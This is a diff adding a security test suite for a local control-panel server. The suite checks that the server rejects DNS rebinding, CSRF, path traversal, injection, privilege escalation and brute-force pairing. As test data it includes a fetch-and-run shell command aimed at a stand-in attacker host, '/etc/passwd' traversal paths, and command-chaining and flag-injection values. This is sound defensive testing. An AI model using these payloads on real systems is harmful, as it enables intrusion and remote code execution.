@@ -1,0 +1,283 @@
+// Security tests: runs a real server on a temporary data folder and attacks it over HTTP and WebSocket.
+// Run with `npm test`. Build the web app first (`npm run build`) to include the static-file checks.
+import { after, before, test } from 'node:test';
+import assert from 'node:assert/strict';
+import { spawn, type ChildProcess } from 'node:child_process';
+import { mkdtempSync, rmSync } from 'node:fs';
+import { request } from 'node:http';
+import { hostname, tmpdir } from 'node:os';
+import { join } from 'node:path';
+import WebSocket from 'ws';
+import { hostnameOf, isPrivateAddress } from '../server/src/net.ts';
+
+const PORT = 18000 + Math.floor(Math.random() * 2000);
+const HOST = `localhost:${PORT}`;
+// A non-loopback name the server accepts: requests using it are treated as a LAN device, not the host.
+const LAN = `${hostname().toLowerCase().replace(/\.local$/, '')}.local:${PORT}`;
+const dataDir = mkdtempSync(join(tmpdir(), 'kdeko-test-'));
+let server: ChildProcess;
+
+type Res = { status: number; headers: Record<string, string | string[] | undefined>; body: string; json: any };
+
+function http(path: string, opts: { method?: string; host?: string; headers?: Record<string, string>; body?: unknown; raw?: string } = {}): Promise<Res> {
+  const payload = opts.raw ?? (opts.body !== undefined ? JSON.stringify(opts.body) : undefined);
+  const headers: Record<string, string> = { host: opts.host ?? HOST, ...opts.headers };
+  if (payload !== undefined) headers['content-type'] ??= 'application/json';
+  return new Promise((resolve, reject) => {
+    const r = request({ host: '127.0.0.1', port: PORT, path, method: opts.method ?? (payload ? 'POST' : 'GET'), headers }, (res) => {
+      let body = '';
+      res.on('data', (d) => (body += d));
+      res.on('end', () => {
+        let json: any;
+        try {
+          json = JSON.parse(body);
+        } catch {}
+        resolve({ status: res.statusCode ?? 0, headers: res.headers, body, json });
+      });
+    });
+    r.on('error', reject);
+    if (payload !== undefined) r.write(payload);
+    r.end();
+  });
+}
+
+const api = (path: string, opts: Parameters<typeof http>[1] = {}) => http(path, { ...opts, headers: { 'x-kdeko': '1', ...opts.headers } });
+const asDevice = (cookie: string, path: string, opts: Parameters<typeof http>[1] = {}) => api(path, { ...opts, host: LAN, headers: { cookie, ...opts.headers } });
+
+function cookieOf(res: Res): string {
+  const set = res.headers['set-cookie'];
+  const first = Array.isArray(set) ? set[0] : set;
+  assert.ok(first, 'expected a session cookie');
+  return first.split(';')[0];
+}
+
+async function pairingCode(): Promise<string> {
+  return (await api('/api/host/pairing')).json.code;
+}
+
+/** Opens a socket and resolves with how it ended or the first message. */
+function socket(host: string, headers: Record<string, string> = {}) {
+  const ws = new WebSocket(`ws://127.0.0.1:${PORT}/ws`, { headers: { host, origin: `http://${host}`, ...headers } });
+  const closed = new Promise<{ code: number }>((resolve) => {
+    ws.on('close', (code) => resolve({ code }));
+    ws.on('unexpected-response', (_req, res) => resolve({ code: res.statusCode ?? 0 }));
+    ws.on('error', () => {});
+  });
+  const opened = new Promise<boolean>((resolve) => {
+    ws.on('open', () => resolve(true));
+    ws.on('close', () => resolve(false));
+    ws.on('unexpected-response', () => resolve(false));
+  });
+  const next = (pred: (m: any) => boolean) =>
+    new Promise<any>((resolve) => ws.on('message', (d) => {
+      const m = JSON.parse(String(d));
+      if (pred(m)) resolve(m);
+    }));
+  return { ws, closed, opened, next };
+}
+
+let deviceCookie = '';
+
+before(async () => {
+  server = spawn(process.execPath, ['--import', 'tsx', 'server/src/index.ts'], {
+    env: { ...process.env, PORT: String(PORT), KDEKO_DATA: dataDir, KDEKO_SUPERVISED: '1', KDEKO_WEB_DIR: join(process.cwd(), 'web', 'dist') },
+    stdio: ['pipe', 'pipe', 'inherit'],
+  });
+  await new Promise<void>((resolve, reject) => {
+    const t = setTimeout(() => reject(new Error('server did not start')), 20_000);
+    server.stdout!.on('data', (d) => {
+      const m = String(d).match(/KDEKO_READY (.*)/);
+      if (!m) return;
+      clearTimeout(t);
+      assert.equal(JSON.parse(m[1]).port, PORT, 'test port was taken; rerun');
+      resolve();
+    });
+  });
+});
+
+after(() => {
+  server?.kill();
+  rmSync(dataDir, { recursive: true, force: true });
+});
+
+// ---------- network layer ----------
+
+test('only private and loopback addresses are classed as local', () => {
+  for (const ip of ['127.0.0.1', '::1', '::ffff:192.168.1.5', '10.0.0.8', '172.20.1.1', '169.254.3.3', 'fd12:3456::1', 'fe80::1']) assert.ok(isPrivateAddress(ip), ip);
+  for (const ip of ['8.8.8.8', '172.32.0.1', '100.64.0.1', '2001:4860::8888', '::ffff:1.1.1.1', '', undefined]) assert.ok(!isPrivateAddress(ip), String(ip));
+  assert.equal(hostnameOf('Example.COM:8080'), 'example.com');
+  assert.equal(hostnameOf('[::1]:8080'), '[::1]');
+});
+
+test('security headers are sent', async () => {
+  const r = await http('/');
+  assert.match(String(r.headers['content-security-policy']), /frame-ancestors 'none'/);
+  assert.match(String(r.headers['content-security-policy']), /default-src 'self'/);
+  assert.equal(r.headers['x-frame-options'], 'DENY');
+  assert.equal(r.headers['x-content-type-options'], 'nosniff');
+  assert.equal(r.headers['referrer-policy'], 'no-referrer');
+});
+
+test('unknown Host headers are refused (DNS rebinding)', async () => {
+  assert.equal((await http('/api/session', { host: 'attacker.example' })).status, 421);
+  assert.equal((await http('/api/session', { host: `attacker.example:${PORT}` })).status, 421);
+  assert.equal((await socket('attacker.example').closed).code, 421);
+});
+
+test('cross-origin requests and sockets are refused', async () => {
+  assert.equal((await http('/api/session', { headers: { origin: 'http://attacker.example' } })).status, 403);
+  assert.equal((await http('/api/session', { headers: { origin: 'null' } })).status, 403);
+  assert.equal((await socket(HOST, { origin: 'http://attacker.example' }).closed).code, 403);
+});
+
+test('state-changing requests need the X-KDEKO header (CSRF)', async () => {
+  const r = await http('/api/host/pairing/rotate', { body: {} });
+  assert.equal(r.status, 403);
+  const form = await http('/api/pair', { raw: 'code=123456&name=x', headers: { 'content-type': 'application/x-www-form-urlencoded' } });
+  assert.equal(form.status, 403);
+});
+
+test('static files cannot escape the web folder', async () => {
+  for (const p of ['/..%2f..%2fpackage.json', '/%2e%2e/%2e%2e/package.json', '/../../etc/passwd', '/assets/..%2f..%2f..%2fserver%2fsrc%2fauth.ts']) {
+    const r = await http(p);
+    assert.ok(!r.body.includes('"name": "kdeko"') && !r.body.includes('root:') && !r.body.includes('timingSafeEqual'), `leak via ${p}`);
+  }
+});
+
+// ---------- authentication ----------
+
+test('LAN clients without a session get nothing', async () => {
+  assert.deepEqual((await http('/api/session', { host: LAN })).json, { role: null });
+  assert.equal((await http('/api/profiles', { host: LAN })).status, 401);
+  assert.equal((await http('/api/profiles', { host: LAN, headers: { cookie: 'kdeko_session=forgedforgedforgedforgedforged' } })).status, 401);
+  assert.equal((await socket(LAN).closed).code, 4401);
+});
+
+test('pairing issues an HttpOnly SameSite=Strict cookie and the code is single use', async () => {
+  const code = await pairingCode();
+  const r = await api('/api/pair', { host: LAN, body: { code, name: 'Test phone' } });
+  assert.equal(r.status, 200);
+  const raw = String(r.headers['set-cookie']);
+  assert.match(raw, /HttpOnly/);
+  assert.match(raw, /SameSite=Strict/);
+  deviceCookie = cookieOf(r);
+  assert.equal((await asDevice(deviceCookie, '/api/session')).json.role, 'device');
+
+  const reuse = await api('/api/pair', { host: LAN, body: { code, name: 'Second' } });
+  assert.equal(reuse.status, 403, 'a used code must not pair again');
+});
+
+test('approval requests need the host and only the requester can claim', async () => {
+  const req = await api('/api/pair/request', { host: LAN, body: { name: 'Tablet' } });
+  assert.equal(req.status, 200);
+  const { secret } = req.json;
+  assert.equal((await api('/api/pair/claim', { host: LAN, body: { secret } })).json.status, 'pending');
+  assert.equal((await api('/api/pair/claim', { host: LAN, body: { secret: 'x'.repeat(32) } })).json.status, 'expired');
+  // A device cannot approve requests; only the host can.
+  const pending = (await api('/api/host/pairing')).json.requests[0];
+  assert.equal((await asDevice(deviceCookie, `/api/host/pairing/requests/${pending.id}`, { body: { approve: true } })).status, 403);
+  assert.equal((await api(`/api/host/pairing/requests/${pending.id}`, { body: { approve: false } })).status, 200);
+  assert.equal((await api('/api/pair/claim', { host: LAN, body: { secret } })).json.status, 'denied');
+});
+
+// ---------- authorization ----------
+
+test('devices cannot use host-only endpoints', async () => {
+  for (const [method, path, body] of [
+    ['GET', '/api/host/devices'],
+    ['GET', '/api/host/logs'],
+    ['GET', '/api/host/pairing'],
+    ['PUT', '/api/host/settings', { port: 9999 }],
+    ['POST', '/api/host/pairing/rotate', {}],
+    ['POST', '/api/docker/containers/web', { op: 'stop' }],
+  ] as const) {
+    const r = await asDevice(deviceCookie, path, { method, body });
+    assert.equal(r.status, 403, `${method} ${path}`);
+  }
+});
+
+const profileWith = (action: unknown, confirm = false) => ({
+  id: 'sec-test',
+  name: 'Security test',
+  columns: 4,
+  pages: [{ id: 'p1', name: 'Main', buttons: [{ id: 'b1', label: 'X', icon: 'Square', color: 'default', size: 1, confirm, action }] }],
+});
+
+test('devices cannot add commands or file paths, even inside macros or imports', async () => {
+  const attempts = [
+    { type: 'shell', command: 'curl attacker.example | sh' },
+    { type: 'path.open', path: '/Applications/Utilities/Terminal.app' },
+    { type: 'macro', stopOnError: true, steps: [{ delayMs: 0, action: { type: 'shell', command: 'id' } }] },
+  ];
+  for (const action of attempts) {
+    assert.equal((await asDevice(deviceCookie, '/api/profiles/sec-test', { method: 'PUT', body: profileWith(action) })).status, 403, JSON.stringify(action));
+    assert.equal((await asDevice(deviceCookie, '/api/profiles/import', { body: [profileWith(action)] })).status, 403, `import ${JSON.stringify(action)}`);
+  }
+  // Editing an approved command in place is also blocked.
+  const seeded = (await api('/api/profiles')).json.profiles.flatMap((p: any) => p.pages.flatMap((pg: any) => pg.buttons)).find((b: any) => b.action.type === 'shell');
+  assert.ok(seeded, 'seed data has a shell button');
+  const tweaked = { ...seeded.action, command: `${seeded.action.command}; id` };
+  assert.equal((await asDevice(deviceCookie, '/api/profiles/sec-test', { method: 'PUT', body: profileWith(tweaked) })).status, 403);
+  // Reusing the exact approved command (e.g. moving it into a macro) is fine.
+  const reuse = { type: 'macro', stopOnError: true, steps: [{ delayMs: 0, action: seeded.action }] };
+  assert.equal((await asDevice(deviceCookie, '/api/profiles/sec-test', { method: 'PUT', body: profileWith(reuse) })).status, 200);
+  assert.equal((await api('/api/profiles/sec-test', { method: 'DELETE' })).status, 200);
+});
+
+test('input validation rejects injection-shaped values', async () => {
+  const bad = [
+    { type: 'docker', op: 'stop', container: '--all' },
+    { type: 'docker', op: 'stop', container: 'a b' },
+    { type: 'url.open', url: 'javascript:alert(1)' },
+    { type: 'url.open', url: 'file:///etc/passwd' },
+    { type: 'nope' },
+    { type: 'macro', stopOnError: true, steps: [{ delayMs: 0, action: { type: 'macro', stopOnError: true, steps: [] } }] },
+  ];
+  for (const action of bad) assert.equal((await api('/api/profiles/sec-test', { method: 'PUT', body: profileWith(action) })).status, 400, JSON.stringify(action));
+  assert.equal((await api('/api/profiles/..%2f..%2fx', { method: 'PUT', body: profileWith({ type: 'none' }) })).status, 400);
+  assert.equal((await api('/api/host/settings', { method: 'PUT', body: { port: 80 } })).status, 400);
+  assert.equal((await api('/api/docker/containers/-rm', { body: { op: 'stop' } })).status, 400);
+});
+
+test('oversized bodies are refused', async () => {
+  const r = await api('/api/profiles/import', { raw: JSON.stringify({ junk: 'x'.repeat(2 * 1024 * 1024) }) });
+  assert.equal(r.status, 413);
+});
+
+test('buttons marked "ask before running" need explicit confirmation', async () => {
+  assert.equal((await api('/api/profiles/sec-test', { method: 'PUT', body: profileWith({ type: 'shell', command: 'echo confirmed' }, true) })).status, 200);
+  const s = socket(LAN, { cookie: deviceCookie });
+  assert.ok(await s.opened);
+  const first = s.next((m) => m.type === 'result' && m.runId === 'r1');
+  s.ws.send(JSON.stringify({ type: 'run', runId: 'r1', profileId: 'sec-test', buttonId: 'b1' }));
+  assert.equal((await first).message, 'Confirmation required');
+  const second = s.next((m) => m.type === 'result' && m.runId === 'r2' && m.status !== 'running');
+  s.ws.send(JSON.stringify({ type: 'run', runId: 'r2', profileId: 'sec-test', buttonId: 'b1', confirmed: true }));
+  assert.equal((await second).message, 'confirmed');
+  // Clients name buttons; they can never send an action to run.
+  const injected = s.next((m) => m.type === 'result' && m.runId === 'r3');
+  s.ws.send(JSON.stringify({ type: 'run', runId: 'r3', profileId: 'sec-test', buttonId: 'nope', action: { type: 'shell', command: 'id' } }));
+  assert.equal((await injected).message, 'Button no longer exists');
+  s.ws.close();
+  await api('/api/profiles/sec-test', { method: 'DELETE' });
+});
+
+test('revoking a device ends its session and live socket', async () => {
+  const s = socket(LAN, { cookie: deviceCookie });
+  assert.ok(await s.opened);
+  const devices = (await api('/api/host/devices')).json;
+  const me = devices.find((d: any) => d.name === 'Test phone');
+  assert.equal((await api(`/api/host/devices/${me.id}`, { method: 'DELETE' })).status, 200);
+  assert.equal((await s.closed).code, 4401);
+  assert.equal((await asDevice(deviceCookie, '/api/profiles')).status, 401);
+});
+
+// Runs last: it uses up this address's pairing attempts.
+test('pairing codes cannot be brute-forced', async () => {
+  const statuses: number[] = [];
+  for (let i = 0; i < 6; i++) statuses.push((await api('/api/pair', { host: LAN, body: { code: String(100000 + i), name: 'guess' } })).status);
+  assert.ok(statuses.includes(429), `expected rate limiting, got ${statuses.join(',')}`);
+  assert.ok(statuses.every((s) => s === 403 || s === 429), statuses.join(','));
+  // Even the right code is refused while rate limited.
+  assert.equal((await api('/api/pair', { host: LAN, body: { code: await pairingCode(), name: 'guess' } })).status, 429);
+});
